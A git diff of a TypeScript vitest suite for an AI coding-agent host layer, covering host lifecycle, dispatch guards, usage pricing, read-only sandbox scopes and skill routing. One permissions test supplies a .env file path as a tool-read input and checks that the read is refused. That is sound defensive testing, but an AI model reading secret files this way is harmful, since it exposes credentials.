@@ -1,3 +1,4 @@
+import type { ChildProcessWithoutNullStreams } from 'node:child_process';
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest';
 import path from 'node:path';
 import os from 'node:os';
@@ -11,10 +12,12 @@ import {
   isExactNoRolloutThreadResumeError,
 } from './index.js';
 import { CodexForkError } from './fork-error.js';
-import { Session } from '../../session.js';
+import { MANUAL_ABORT_RECOVERY_GRACE_MS, Session } from '../../session.js';
 import { withFastModePolicy } from '../shared/fast-mode-policy.js';
+import { LIBRARY_READ_ROOT, withLibraryNativeReadContext } from '../shared/library-native-read.js';
 import { AUTO_REVIEW_CONTINUATION_POLICY } from '../shared/continuation-policy.js';
-import { Method, type TurnStartParams } from './app-server/protocol.js';
+import { assembleSystemPromptSections } from '../shared/system-prompt-sections.js';
+import { Method, type CodexErrorInfo, type TurnStartParams } from './app-server/protocol.js';
 import type { Effort } from '../../types/common.js';
 import type { AppServerHost, ThreadEventHandlers } from './app-server/host.js';
 import {
@@ -26,11 +29,14 @@ import {
   CodexResumePreparationBlockedError,
   AgentNotAuthenticatedError,
   AgentStartupStoppedError,
+  AgentStartupResourcesReleasedError,
+  AgentStartupCleanupPendingError,
   type AgentDeps,
   type AgentSessionHandle,
   type TurnPermissionPolicy,
 } from '../base-agent.js';
 import type { AuthAdapter } from '../../interfaces/auth-adapter.js';
+import { ACCOUNT_PROVIDER_ID, CODEX_AUTH_ADAPTER_ENTRY_INPUTS, CODEX_AUTH_ADAPTER_INPUTS_BY_PATH } from './__tests__/authAdapterEntryInputs.js';
 import { NATIVE_SUBSCRIPTION_ACCOUNT, type NativeSubscriptionAccount } from '../../interfaces/auth-adapter.js';
 import type { AgentEvent as CoreAgentEvent, InteractionDecision, InteractionRequest } from '../../types/events.js';
 import type { Logger } from '../../interfaces/logger.js';
@@ -38,6 +44,7 @@ import {
   AUTO_REVIEW_CONFIRM_UNDELIVERED_CODE,
   AUTO_REVIEW_UNAVAILABLE_METADATA_KEY,
   AUTO_REVIEW_UNAVAILABLE_PROMPT_TEXT,
+  MAX_AUTO_REVIEW_ACTION_TEXT_CHARS,
   type AutoReviewDelegate,
   type AutoReviewRequest,
 } from '../shared/auto-review-decision.js';
@@ -47,7 +54,7 @@ type LooseThreadEventHandlers = {
   [K in keyof ThreadEventHandlers]?: (...args: any[]) => any;
 };
 
-const { MockCodexTransport, createdTransports, createdStdioOptions } = vi.hoisted(() => {
+const { MockCodexTransport, createdTransports, createdStdioOptions, spawnedChildren } = vi.hoisted(() => {
   type LineHandler = (line: string) => void;
   type StderrHandler = (line: string) => void;
   type CloseHandler = (info: { reason: string }) => void;
@@ -240,7 +247,6 @@ const { MockCodexTransport, createdTransports, createdStdioOptions } = vi.hoiste
           handler({ reason });
         }
       }
-      // Logical closure can precede confirmed physical exit; rechecks still fail until cleared.
       if (MockCodexTransport.closeError) throw MockCodexTransport.closeError;
     }
 
@@ -271,22 +277,26 @@ const { MockCodexTransport, createdTransports, createdStdioOptions } = vi.hoiste
   }
 
   const createdTransports: MockCodexTransport[] = [];
+  const spawnedChildren: ChildProcessWithoutNullStreams[] = [];
   const createdStdioOptions: Array<{
     extraArgs?: string[];
     env?: Record<string, string>;
-    onProcessSpawned?: (pid: number) => void | (() => void);
+    onProcessSpawned?: (pid: number, child: ChildProcessWithoutNullStreams) => void | (() => void);
   }> = [];
-  return { MockCodexTransport, createdTransports, createdStdioOptions };
+  return { MockCodexTransport, createdTransports, createdStdioOptions, spawnedChildren };
 });
 
 vi.mock('./app-server/stdioTransport.js', () => ({
   createStdioTransport: (opts: {
     extraArgs?: string[];
     env?: Record<string, string>;
-    onProcessSpawned?: (pid: number) => void | (() => void);
+    onProcessSpawned?: (pid: number, child: ChildProcessWithoutNullStreams) => void | (() => void);
   }) => {
     createdStdioOptions.push(opts);
-    opts.onProcessSpawned?.(7_000 + createdStdioOptions.length);
+    const pid = 7_000 + createdStdioOptions.length;
+    const child = { pid } as ChildProcessWithoutNullStreams;
+    spawnedChildren.push(child);
+    opts.onProcessSpawned?.(pid, child);
     const transport = new MockCodexTransport(opts.extraArgs);
     createdTransports.push(transport);
     return transport;
@@ -297,6 +307,7 @@ beforeEach(() => {
   MockCodexTransport.userAgent = 'mock-codex';
   createdTransports.length = 0;
   createdStdioOptions.length = 0;
+  spawnedChildren.length = 0;
   MockCodexTransport.threadSeq = 1;
   MockCodexTransport.failThreadStart = false;
   MockCodexTransport.dropThreadUnsubscribe = false;
@@ -605,7 +616,6 @@ describe('Codex archive synchronization', () => {
     try {
       await agent.syncThreadArchiveState({ threadId: 'archived-thread', archived: true, assertCurrent: () => {} });
       expect(createdTransports).toHaveLength(1);
-      // Archive hosts never run turns; the host builds no MCP bridge for them.
       expect(prepareCodexExtraSpawnConfig).toHaveBeenCalledWith(expect.anything(), expect.objectContaining({
         hostPurpose: 'control-plane', nativeStorageOnly: true,
       }));
@@ -613,6 +623,45 @@ describe('Codex archive synchronization', () => {
       expect(recordCodexThreadLocation).toHaveBeenCalledWith('archived-thread', '/state', '/history/archived_sessions/rollout.jsonl');
       await agent.releaseArchiveHosts();
       expect(createdTransports[0].closed).toBe(true);
+    } finally { await agent.dispose(); }
+  });
+
+  it('does not poison createHost seq or log ERROR when host creation fails before registration', async () => {
+    MockCodexTransport.onCreate = transport => transport.setMockResponse('thread/read', { result: {
+      thread: { id: 'archived-thread', path: '/history/archived_sessions/rollout.jsonl' },
+    } });
+    let authenticated = false;
+    const deps = createDeps({}, {
+      resolveCodexThreadStorage: async () => ({ historyHome: '/history', sqliteHome: '/state' }),
+    });
+    deps.auth.getState = vi.fn(async () => (
+      authenticated
+        ? { authenticated: true, authSource: 'api-key' as const }
+        : { authenticated: false, errorReason: 'no_credentials' }
+    ));
+    const infoSpy = vi.spyOn(deps.logger, 'info');
+    const errorSpy = vi.spyOn(deps.logger, 'error');
+    const agent = new CodexAgent(deps);
+    try {
+      await expect(
+        agent.syncThreadArchiveState({ threadId: 'archived-1', archived: true, assertCurrent: () => {} }),
+      ).rejects.toThrow(/codex not authenticated/);
+      await expect(
+        agent.syncThreadArchiveState({ threadId: 'archived-2', archived: true, assertCurrent: () => {} }),
+      ).rejects.toThrow(/codex not authenticated/);
+      expect(createdTransports).toHaveLength(0);
+      expect(errorSpy).not.toHaveBeenCalledWith('codex createHost: spawning app-server', expect.anything());
+      expect(infoSpy).not.toHaveBeenCalledWith('codex createHost: spawning app-server', expect.anything());
+
+      authenticated = true;
+      await agent.syncThreadArchiveState({ threadId: 'archived-thread', archived: true, assertCurrent: () => {} });
+      expect(createdTransports).toHaveLength(1);
+      expect(infoSpy).toHaveBeenCalledWith(
+        'codex createHost: spawning app-server',
+        expect.objectContaining({ seq: 1, hadHost: false }),
+      );
+      expect(errorSpy).not.toHaveBeenCalledWith('codex createHost: spawning app-server', expect.anything());
+      await agent.releaseArchiveHosts();
     } finally { await agent.dispose(); }
   });
 });
@@ -738,7 +787,6 @@ describe('Codex official OAuth host isolation', () => {
       if (window.endsWith('failure')) {
         rejectExit(new Error('writer exit failed'));
         await retirement;
-        // Even removal of the current registry entry cannot erase the exact host's failure.
         internals.retiringHosts.delete('local');
         releaseQuery();
         await expect(decision).rejects.toThrow('writer exit failed');
@@ -970,6 +1018,49 @@ describe('Codex official OAuth host isolation', () => {
     } finally {
       await agent.dispose();
       await fs.rm(workingDir, { recursive: true, force: true });
+    }
+  });
+
+  it('leaves the local configuration generation unchanged when admission expires during retirement', async () => {
+    const agent = new CodexAgent(isolatedDeps());
+    const { promise: closing, resolve: signalClosing } = Promise.withResolvers<void>();
+    const { promise: resume, resolve: finishClose } = Promise.withResolvers<void>();
+    try {
+      await agent.startSession({ sessionId: 'hold-during-retire', model: 'gpt-5.4', workingDir: '/repo' });
+      const transport = createdTransports[0];
+      const close = transport.close.bind(transport);
+      vi.spyOn(transport, 'close').mockImplementationOnce(async (reason) => {
+        signalClosing();
+        await resume;
+        await close(reason);
+      });
+      const guard = await agent.beginLocalHostCredentialChange('provider snapshot changed', { allLocalHosts: true, forceRetire: true });
+      const configurationKey = 'local-mcp-refresh';
+      const before = agent['hostGenerations'].get(configurationKey);
+      const refusal = new Error('profile admission expired');
+      let held = false;
+      try {
+        const retirement = guard.retireActiveHost(() => { if (held) throw refusal; });
+        const outcome = retirement.catch(error => error);
+        await Promise.race([closing, retirement]);
+        held = true;
+        finishClose();
+        expect(await outcome).toBe(refusal);
+        expect(transport.closed).toBe(true);
+        expect(agent['hostGenerations'].get(configurationKey)).toBe(before);
+      } finally {
+        guard.release();
+      }
+      const next = await agent.beginLocalHostCredentialChange('next provider change', { allLocalHosts: true, forceRetire: true });
+      try {
+        await next.retireActiveHost();
+        expect(agent['hostGenerations'].get(configurationKey)).not.toBe(before);
+      } finally {
+        next.release();
+      }
+    } finally {
+      finishClose();
+      await agent.dispose();
     }
   });
 
@@ -1326,9 +1417,6 @@ describe('CodexAgent spawn configuration', () => {
   });
 
   it('a refused MCP refresh does not make a starting session reselect its route or respawn', async () => {
-    // 2026-10-19:hook-control 每 2 秒重试一次因伙伴会话 busy 而被拒绝的 MCP 刷新;此前预约就推进
-    // 配置代次,正在启动的会话每次都判定「路由已变」重来,7 次后以 LAZY_CREATE_FAILED 失败。
-    // 被拒绝的变更没有改变任何 host:启动中的会话必须沿用原路由、只 spawn 一次。
     const started = deferred<void>();
     const finish = deferred<void>();
     const resolvePolicy = vi.fn(async () => 'legacy-shared' as const);
@@ -1450,8 +1538,6 @@ describe('CodexAgent spawn configuration', () => {
       .then(guard => { acquired = true; return guard; });
     await Promise.resolve();
     expect(acquired).toBe(false);
-    // A bridge replacement failure must release its reservation without
-    // releasing a later refresh that has already acquired admission.
     first.release();
     const second = await secondPromise;
     first.release();
@@ -1686,7 +1772,8 @@ describe('CodexAgent oneShot Goal ownership', () => {
     MockCodexTransport.onCreate = transport => {
       transport.setMockResponse(Method.TurnStart, { result: { turn: { id: 'one-shot-turn' } } });
     };
-    const pending = agent.oneShot(prompt, { timeoutMs: 2_000 });
+    const onUsage = vi.fn();
+    const pending = agent.oneShot(prompt, { timeoutMs: 2_000, onUsage });
     void pending.catch(() => undefined);
     try {
       await vi.waitFor(() => expect(createdTransports[0]?.lines.some(line =>
@@ -1701,7 +1788,13 @@ describe('CodexAgent oneShot Goal ownership', () => {
       transport.emitMockLine({ method: 'item/completed', params: {
         threadId, turnId: 'one-shot-turn', item: { type: 'agentMessage', id: 'answer', text: 'Bounded result' },
       } });
+      transport.emitMockLine({ method: 'thread/tokenUsage/updated', params: { threadId, turnId: 'one-shot-turn',
+        tokenUsage: { total: { inputTokens: 100, cachedInputTokens: 20, outputTokens: 5, reasoningOutputTokens: 0, totalTokens: 105 },
+          last: { inputTokens: 100, cachedInputTokens: 20, outputTokens: 5, reasoningOutputTokens: 0, totalTokens: 105 } } } });
+      transport.emitMockLine({ method: 'turn/completed', params: { threadId, turn: { id: 'one-shot-turn', status: 'completed', items: [] } } });
       await expect(pending).resolves.toBe('Bounded result');
+      expect(onUsage).toHaveBeenCalledOnce();
+      expect(onUsage).toHaveBeenCalledWith(expect.objectContaining({ inputTokens: 80, cacheReadTokens: 20, outputTokens: 5 }));
       expect(transport.lines.map(line => JSON.parse(line)).filter(message =>
         message.method === Method.ThreadUnsubscribe)).toEqual([
         expect.objectContaining({ params: { threadId } }),
@@ -1719,8 +1812,6 @@ describe('CodexAgent oneShot dispatch guard', () => {
     const order: string[] = [];
     const ensureStarted = vi.fn(async () => {
       order.push('ensureStarted');
-      // Model the owning workflow being replaced while the Codex host is
-      // starting. The final guard must run after this await and before any RPC.
       await Promise.resolve();
     });
     const request = vi.fn(async () => {
@@ -1752,7 +1843,9 @@ describe('CodexAgent oneShot dispatch guard', () => {
   it('rechecks ownership before turn/start and releases the temporary thread', async () => {
     const agent = new CodexAgent(createDeps());
     const request = vi.fn(async (method: string) => {
-      if (method === Method.ThreadStart) return { thread: { id: 'thread-before-turn-guard' } };
+      if (method === Method.ThreadStart) {
+        return { thread: { id: 'thread-before-turn-guard' }, model: 'server-default-model' };
+      }
       throw new Error(`unexpected request: ${method}`);
     });
     const release = vi.fn(async () => undefined);
@@ -1769,7 +1862,7 @@ describe('CodexAgent oneShot dispatch guard', () => {
     });
 
     const beforeDispatch = vi
-      .fn<() => Promise<boolean>>()
+      .fn<(route?: { model?: string }) => Promise<boolean>>()
       .mockResolvedValueOnce(true)
       .mockResolvedValueOnce(false);
 
@@ -1777,12 +1870,46 @@ describe('CodexAgent oneShot dispatch guard', () => {
       .rejects.toMatchObject({ name: 'OneShotError', reason: 'network' });
 
     expect(beforeDispatch).toHaveBeenCalledTimes(2);
+    expect(beforeDispatch).toHaveBeenNthCalledWith(1);
+    expect(beforeDispatch).toHaveBeenNthCalledWith(2, { model: 'server-default-model' });
     expect(request).toHaveBeenCalledTimes(1);
-    expect(request).toHaveBeenCalledWith(Method.ThreadStart, expect.any(Object));
+    expect(request).toHaveBeenCalledWith(Method.ThreadStart, expect.not.objectContaining({ model: expect.anything() }));
     expect(request).not.toHaveBeenCalledWith(Method.TurnStart, expect.any(Object));
     expect(subscribeThread).toHaveBeenCalledWith('thread-before-turn-guard', expect.any(Object));
     expect(release).toHaveBeenCalledOnce();
   });
+
+  for (const ends of ['after the first guard', 'after the guard before turn/start'] as const) {
+    it(`sends no further app-server write when the admission ends ${ends}`, async () => {
+      const agent = new CodexAgent(createDeps());
+      const writes: string[] = [];
+      const request = vi.fn(async (method: string, _params?: unknown, opts?: { beforeDispatch?: (process: object) => void }) => {
+        opts?.beforeDispatch?.({});
+        writes.push(method);
+        if (method === Method.ThreadStart) return { thread: { id: 'thread-admission' }, model: 'server-default-model' };
+        throw new Error(`unexpected request: ${method}`);
+      });
+      const release = vi.fn(async () => undefined);
+      const host = { ensureStarted: vi.fn(async () => undefined), request, subscribeThread: vi.fn(() => ({ release })) };
+      (agent as any).hosts.set('test-utility-host', host);
+      Object.defineProperty(agent, 'getUtilityHost', {
+        value: vi.fn(async () => ({ key: 'test-utility-host', host })),
+        configurable: true,
+      });
+      let admitted = true;
+      const beforeDispatch = vi.fn(async (route?: { model?: string }) => {
+        if ((ends === 'after the first guard') === (route === undefined)) queueMicrotask(() => { admitted = false; });
+        return true;
+      });
+
+      await expect(agent.oneShot('name this task', { beforeDispatch, dispatchAdmitted: () => admitted }))
+        .rejects.toMatchObject({ name: 'OneShotError', reason: 'network' });
+
+      expect(admitted).toBe(false);
+      expect(writes).toEqual(ends === 'after the first guard' ? [] : [Method.ThreadStart]);
+      expect(release).toHaveBeenCalledTimes(ends === 'after the first guard' ? 0 : 1);
+    });
+  }
 });
 
 function deferred<T>() {
@@ -1866,11 +1993,16 @@ function installFakeHost(
       catalogModel: string;
       reasoningEffort: import('./app-server/protocol.js').ReasoningEffort | null;
     };
+    smartSubagentRoutes?: Array<{
+      providerId: string;
+      catalogModel: string;
+    }>;
     observedSubagentIdentities?: Record<string, { model: string; reasoningEffort?: string }>;
     openAiWebSocketsEnabled?: boolean;
     userAgent?: string;
     codexHome?: string;
     activeThreadIds?: string[];
+    nativeRequestCatalog?: ReturnType<AppServerHost['getNativeRequestCatalog']>;
     buildSessionMcpConfig?: (sessionInstanceId?: string) => Record<string, unknown>;
   } = {},
 ) {
@@ -1879,7 +2011,8 @@ function installFakeHost(
     ...(opts.codexHome ? { codexHome: opts.codexHome } : {}),
   }));
   let threadHandlers: LooseThreadEventHandlers | null = null;
-  const request = vi.fn(async (method: string, params: unknown): Promise<unknown> => {
+  const request = vi.fn(async (method: string, params: unknown, options?: { beforeDispatch?: () => void }): Promise<unknown> => {
+    if (method === Method.ThreadSettingsUpdate) options?.beforeDispatch?.();
     if (requestImpl) {
       const response = await requestImpl(method, params);
       if (response !== undefined) return response;
@@ -1925,6 +2058,7 @@ function installFakeHost(
     return { release: vi.fn() };
   });
   const unsubscribeThread = vi.fn(async () => {});
+  const getNativeRequestCatalog = vi.fn(() => opts.nativeRequestCatalog ?? { kind: 'unconfirmed' });
   const hasThreadSubscription = vi.fn((threadId: string) =>
     opts.activeThreadIds?.includes(threadId) === true,
   );
@@ -1976,6 +2110,7 @@ function installFakeHost(
   );
   const getSubagentModelFallback = vi.fn(() => opts.subagentModelFallback);
   const getSubagentRoute = vi.fn(() => opts.subagentRoute);
+  const getSmartSubagentRoutes = vi.fn(() => opts.smartSubagentRoutes);
   const getObservedSubagentIdentity = vi.fn(
     (childThreadId: string) => opts.observedSubagentIdentities?.[childThreadId],
   );
@@ -1985,13 +2120,13 @@ function installFakeHost(
     retire: vi.fn(async () => {}),
     notifySubscribersOfForcedRetire: vi.fn(),
     ensureStarted,
-    // startSession 的 initialize 直调走限时变体 (codex R13 P1): fake 里
-    // 直接委托 ensureStarted (超时语义由 host.test.ts 的真 transport 覆盖)。
     ensureStartedWithTimeout: vi.fn(async (_timeoutMs: number, _label: string) => ensureStarted()),
     request,
     subscribeThread,
     unsubscribeThread,
+    getNativeRequestCatalog,
     hasThreadSubscription,
+    captureThreadResumeOwnership: vi.fn((threadId: string) => () => !hasThreadSubscription(threadId)),
     isCodexProxyActive,
     isCodexBrowserUseAvailable,
     getCodexBrowserUseVersion,
@@ -2005,12 +2140,11 @@ function installFakeHost(
     getSessionMcpConfig,
     getSubagentModelFallback,
     getSubagentRoute,
+    getSmartSubagentRoutes,
     getObservedSubagentIdentity,
     getOpenAiWebSocketsEnabled,
     getConnectionId: () => opts.connectionId ?? 'test-connection',
     getThreadHandlers: () => threadHandlers,
-    // 0.145 不给 spawn 子线程发 thread/started,session 层改为从 spawn item 主动
-    // 登记血缘;fake 里只记录调用,路由行为由 host.test.ts 的真 transport 覆盖。
     reserveDescendantLineage: vi.fn(),
     registerDescendantLineage: vi.fn(),
     discardPendingDescendantLineage: vi.fn(),
@@ -2064,8 +2198,6 @@ describe('CodexAgent permissions', () => {
     await handle.close();
   });
 
-  // L09: public stop handles must notify the Main hook only after interrupt ACK.
-  // Unit tier; a deferred ACK distinguishes capture, success, rejection and late confirmation.
   it.each(['graceful', 'abort'] as const)('%s stop cancels captured App calls only after ACK', async mode => {
     const ack = deferred<Record<string, never>>();
     const cancel = vi.fn();
@@ -2137,8 +2269,6 @@ describe('CodexAgent permissions', () => {
       const params = host.request.mock.calls.find(
         ([method]) => method === (resume ? Method.ThreadResume : Method.ThreadStart),
       )?.[1] as { config: Record<string, unknown> };
-      // A native create_goal would start a second loop outside the Host's
-      // pause/budget controls and lose turnOrigin after its first completion.
       expect(params.config['features.goals']).toBe(false);
     } finally {
       await handle.close();
@@ -2160,7 +2290,6 @@ describe('CodexAgent permissions', () => {
       const params = host.request.mock.calls.find(
         ([method]) => method === (resume ? Method.ThreadResume : Method.ThreadStart),
       )?.[1] as { config: Record<string, unknown> };
-      // The app-server is shared by tasks, so the variables travel with the thread, not the process.
       expect(params.config['shell_environment_policy.set.CINDY_INPUT_HANDOFF_ROUTE']).toBe('route-askpass-task');
       expect(params.config['shell_environment_policy.set.SUDO_ASKPASS']).toBe('/tmp/x/askpass');
     } finally {
@@ -2276,9 +2405,10 @@ describe('CodexAgent permissions', () => {
         keyOverride: 'local-review:session-review',
       }),
     );
-    expect(host.request).toHaveBeenCalledWith(Method.ExperimentalFeatureEnablementSet, {
-      enablement: { memories: false },
-    });
+    expect(host.request.mock.calls.map(([method, params]) => [method, params])).toContainEqual([
+      Method.ExperimentalFeatureEnablementSet,
+      { enablement: { memories: false } },
+    ]);
 
     const threadStart = host.request.mock.calls.find(
       ([method]) => method === Method.ThreadStart,
@@ -2427,7 +2557,6 @@ describe('CodexAgent permissions', () => {
       await expect(read({ namespace: 'untrusted' })).resolves.toMatchObject({ success: false });
       await expect(read({ tool: 'exec_command' })).resolves.toMatchObject({ success: false });
       await expect(read({ arguments: { path: dotenvPath } })).resolves.toMatchObject({ success: false });
-      // Stop after the descriptor opens, before any bytes are returned.
       const open = fs.open.bind(fs);
       const opening = vi.spyOn(fs, 'open').mockImplementationOnce(async (...args) => {
         const file = await open(...args);
@@ -2440,6 +2569,69 @@ describe('CodexAgent permissions', () => {
       await handle.close();
       await expect(read()).resolves.toMatchObject({ success: false });
     }
+    await handle.close();
+  });
+
+  it('keeps the BYOK request identity when a usage frame has no turn origin', async () => {
+    const requestModel = 'byok-openai-codex/gpt-6.1-sol';
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, method => method === Method.TurnStart ? { turn: { id: 'turn-1' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'byok-before-origin', providerId: 'byok-openai-codex',
+      model: requestModel, workingDir: '/repo', resolveUsagePriceVariant: () => ({ priceVariant: 'priority', model: 'gpt-6.1-sol' }) });
+    const handlers = host.getThreadHandlers()!;
+    const events: AgentEvent[] = [];
+    void (async () => { for await (const event of handle.events()) events.push(event); })();
+    handlers.turnStarted!({ threadId: 'start-thread-id', turn: { id: 'turn-1' } });
+    handlers.turnCompleted!({ threadId: 'start-thread-id', turn: { id: 'turn-without-origin', status: 'completed' } });
+    handlers.turnCompleted!({ threadId: 'start-thread-id', turn: { id: 'turn-1', status: 'completed' } });
+    handlers.tokenUsageUpdated!({ threadId: 'start-thread-id', turnId: 'turn-without-origin', tokenUsage: {
+      total: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+      last: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+    } });
+    await waitForExpectation(() => expect(events.some(e => e.type === 'account_usage' &&
+      (e.data as { type?: string }).type === 'codex/usage_receipt')).toBe(true));
+    const receipt = events.find(e => e.type === 'account_usage' &&
+      (e.data as { type?: string }).type === 'codex/usage_receipt');
+    expect((receipt?.data as { usage: { segments: unknown[] } }).usage.segments)
+      .toEqual([expect.objectContaining({ model: 'gpt-6.1-sol', requestModel, priceVariant: 'priority' })]);
+    await handle.close();
+  });
+
+  it.each([
+    { providerId: 'byok-openai-codex', expectedModel: 'served-model' },
+    { providerId: 'openai', expectedModel: 'served-model' },
+  ])('prices $providerId subagent usage with its selected model identity', async ({ providerId, expectedModel }) => {
+    const childModel = providerId === 'openai' ? 'gpt-6.1-sol' : 'byok-openai-codex/gpt-6.1-sol';
+    const observedSubagentIdentities = { 'child-usage': { model: childModel } };
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, method => method === Method.TurnStart ? { turn: { id: 'turn-1' } } : undefined,
+      { observedSubagentIdentities });
+    const handle = await agent.startSession({ sessionId: `child-usage-${providerId}`, providerId,
+      model: childModel, workingDir: '/repo', resolveUsagePriceVariant: () => ({ priceVariant: 'priority', model: 'served-model' }) });
+    const handlers = host.getThreadHandlers()!;
+    const events: AgentEvent[] = [];
+    void (async () => { for await (const event of handle.events()) events.push(event); })();
+    const sending = handle.send({ type: 'user', content: 'hello' });
+    await waitForExpectation(() => expect(host.request.mock.calls.some(([m]) => m === Method.TurnStart)).toBe(true));
+    handlers.turnStarted!({ threadId: 'start-thread-id', turn: { id: 'turn-1' } });
+    handlers.descendantThreadStarted!({ thread: { id: 'child-usage', parentThreadId: 'start-thread-id', model: childModel } });
+    handlers.descendantNotification!('child-usage', 'turn/started', {
+      threadId: 'child-usage', turn: { id: 'child-turn' },
+    });
+    handlers.descendantNotification!('child-usage', 'thread/tokenUsage/updated', {
+      threadId: 'child-usage', turnId: 'child-turn', tokenUsage: {
+        total: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+        last: { totalTokens: 35, inputTokens: 30, outputTokens: 5, cachedInputTokens: 10 },
+      },
+    });
+    await waitForExpectation(() => expect(events.some(e => e.type === 'account_usage' &&
+      (e.data as { type?: string }).type === 'codex/usage_receipt')).toBe(true));
+    const receipt = events.find(e => e.type === 'account_usage' &&
+      (e.data as { type?: string }).type === 'codex/usage_receipt');
+    expect((receipt?.data as { usage: { segments: unknown[] } }).usage.segments)
+      .toEqual([expect.objectContaining({ model: expectedModel, requestModel: childModel, priceVariant: 'priority', modelConfirmed: true })]);
+    handlers.turnCompleted!({ threadId: 'start-thread-id', turn: { id: 'turn-1', status: 'completed' } });
+    await sending;
     await handle.close();
   });
 
@@ -2535,6 +2727,53 @@ describe('CodexAgent permissions', () => {
       host.request.mock.calls.filter(([method]) => method === Method.TurnStart).at(-1)?.[1],
     ).toMatchObject({ sandboxPolicy: { type: 'workspaceWrite' } });
     await handle.close();
+  });
+
+  it('keeps a group read-only scope when starting a turn with linked projects', async () => {
+    const workspace = await fs.mkdtemp(path.join(os.tmpdir(), 'codex-group-workspace-'));
+    const reference = await fs.mkdtemp(path.join(os.tmpdir(), 'codex-group-reference-'));
+    tempRoots.push(workspace, reference);
+    const referenceRoot = await fs.realpath(reference);
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(
+      agent,
+      (method) => {
+        if (method === Method.ConfigRead) return { config: {} };
+        if (method === Method.McpServerStatusList) return { data: [], nextCursor: null };
+        if (method === Method.SkillsList) return { data: [] };
+        if (method === Method.TurnStart) return { turn: { id: 'turn-group-readonly' } };
+        return undefined;
+      },
+      { userAgent: 'mock-codex/0.156.0' },
+    );
+    const handle = await agent.startSession({
+      sessionId: 'group-readonly', model: 'gpt-5.5', workingDir: workspace,
+      extraDirs: [reference], readOnlyTools: true, permissionMode: 'bypassPermissions',
+    });
+    try {
+      const thread = host.request.mock.calls.find(([method]) => method === Method.ThreadStart)?.[1];
+      expect(thread).toMatchObject({
+        permissions: 'cindy-review-readonly',
+        approvalPolicy: 'never',
+        runtimeWorkspaceRoots: [workspace],
+        config: {
+          'permissions.cindy-review-readonly': {
+            filesystem: {
+              ':root': 'deny',
+              ':workspace_roots': { '.': 'read' },
+              [referenceRoot]: { '.': 'read' },
+            },
+            network: { enabled: false },
+          },
+        },
+      });
+      await handle.send({ type: 'user', content: 'Summarize the linked project.' });
+      const turn = host.request.mock.calls.find(([method]) => method === Method.TurnStart)?.[1];
+      expect(turn).toMatchObject({ approvalPolicy: 'never', runtimeWorkspaceRoots: [workspace] });
+      expect(turn).not.toHaveProperty('sandboxPolicy');
+    } finally {
+      await handle.close();
+    }
   });
 
   it('fails closed when Review sees an unknown runtime-only MCP server', async () => {
@@ -2708,7 +2947,6 @@ describe('CodexAgent permissions', () => {
       suggestions: undefined,
     });
     if (!handle.setPermissionMode) throw new Error('expected setPermissionMode');
-    // Owner takeover must apply to subsequent approvals in this same policy turn.
     await handle.setPermissionMode('bypassPermissions');
     await expect(handlers.commandExecutionApproval({
       threadId: 'start-thread-id', turnId: 'turn-wechat-policy', itemId: 'cmd-owner-takeover',
@@ -3053,6 +3291,87 @@ describe('CodexAgent capability routing', () => {
     await resumeHandle.close();
   });
 
+  it.each(['start', 'resume'] as const)(
+    'reuses the freshly reloaded skills/list snapshot for capability routing on %s instead of querying twice',
+    async (operation) => {
+      const restrictedSkillPath =
+        '/home/dash/.codex/plugins/cache/openai-bundled/computer-use/1.0.0/skills/computer-use/SKILL.md';
+      const brokenRestrictedPath =
+        '/home/dash/.codex/plugins/cache/openai-bundled/computer-use/1.0.0/skills/broken/SKILL.md';
+      const disabledUserSkillPath = '/home/dash/.codex/skills/disabled-user-skill/SKILL.md';
+      const prepareCodexSkills = vi.fn(async () => {});
+      const agent = new CodexAgent(createDeps({}, { capabilityRouting, prepareCodexSkills }));
+      const host = installFakeHost(
+        agent,
+        (method, params) => {
+          if (method !== Method.SkillsList) return undefined;
+          const { cwds = ['/repo'] } = params as { cwds?: string[] };
+          return {
+            data: cwds.map((cwd) => ({
+              cwd,
+              skills: [
+                {
+                  name: 'computer-use:computer-use',
+                  description: 'Control local Mac apps',
+                  path: restrictedSkillPath,
+                  scope: 'user',
+                  enabled: true,
+                },
+                {
+                  name: 'disabled-user-skill',
+                  description: 'Already disabled by the user',
+                  path: disabledUserSkillPath,
+                  scope: 'user',
+                  enabled: false,
+                },
+              ],
+              errors: [{ path: brokenRestrictedPath, message: 'invalid metadata' }],
+            })),
+          };
+        },
+        {
+          codexHome: '/tmp/mock-codex-home',
+          userAgent: 'mock-codex/0.145.0',
+        },
+      );
+      try {
+        const handle = await agent.startSession({
+          sessionId: `session-capability-reuse-${operation}`,
+          model: 'gpt-5.4',
+          workingDir: '/repo',
+          ...(operation === 'resume'
+            ? { resumeSessionId: '123e4567-e89b-12d3-a456-426614174000' }
+            : {}),
+        });
+        const skillsListCalls = host.request.mock.calls.filter(
+          ([method]) => method === Method.SkillsList,
+        );
+        expect(prepareCodexSkills).toHaveBeenCalledTimes(1);
+        expect(skillsListCalls).toHaveLength(1);
+        expect(skillsListCalls[0]?.[1]).toEqual({
+          cwds: ['/repo'],
+          forceReload: true,
+          perCwdExtraUserRoots: null,
+        });
+        const threadMethod = operation === 'resume' ? Method.ThreadResume : Method.ThreadStart;
+        const threadParams = host.request.mock.calls.find(
+          ([method]) => method === threadMethod,
+        )?.[1] as { config?: Record<string, unknown> };
+        expect(threadParams.config).toMatchObject({
+          'plugins."computer-use@openai-bundled".enabled': false,
+          'skills.config': [
+            { path: brokenRestrictedPath, enabled: false },
+            { path: restrictedSkillPath, enabled: false },
+            { path: disabledUserSkillPath, enabled: false },
+          ],
+        });
+        await handle.close();
+      } finally {
+        await agent.dispose();
+      }
+    },
+  );
+
   it('keeps the plugin enabled when Cindy Computer Use is unavailable but hides its incompatible Skill', async () => {
     const compatibilityOnlyRouting = {
       overrides: [capabilityRouting.overrides[1]],
@@ -3360,8 +3679,6 @@ describe('CodexAgent capability routing', () => {
     if (!explicitHandlers?.mcpServerElicitation) {
       throw new Error('expected mcpServerElicitation handler');
     }
-    // The routed runtime name alone is not enough: without app-server
-    // provenance we cannot distinguish the plugin overlay from another source.
     await expect(
       explicitHandlers.mcpServerElicitation(request('turn-explicit-feishu')),
